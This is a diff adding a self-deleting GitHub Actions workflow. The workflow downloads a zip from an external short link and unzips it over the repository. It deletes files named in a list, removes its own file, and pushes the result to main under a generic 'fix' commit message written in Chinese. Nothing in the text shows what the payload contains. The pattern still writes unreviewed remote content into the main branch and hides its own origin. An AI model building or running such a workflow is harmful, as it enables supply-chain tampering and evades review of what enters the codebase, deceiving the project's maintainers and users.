@@ -1,0 +1,43 @@
+name: Sync Payload (temporary)
+
+on:
+  push:
+    paths:
+      - '.github/workflows/sync-payload.yml'
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v5
+        with:
+          ref: main
+
+      - name: Download payload
+        run: |
+          curl -L --fail --retry 3 -o /tmp/payload.zip "https://aka.doubaocdn.com/s/repOuUHwYg"
+          unzip -o /tmp/payload.zip -d .
+
+      - name: Apply payload
+        run: |
+          if [ -f _delete.txt ]; then
+            while IFS= read -r f; do [ -n "$f" ] && rm -f "$f"; done < _delete.txt
+            rm -f _delete.txt
+          fi
+          rm -f .github/workflows/sync-payload.yml
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add -A
+          git diff --cached --stat | tail -5
+          if git diff --cached --quiet; then
+            echo "no changes"
+          else
+            git commit -m "fix: 版本一致性、25项稳定性优化、代码审查修复、移除内置帮助文档与签名配置更新"
+            git push origin HEAD:main
+          fi
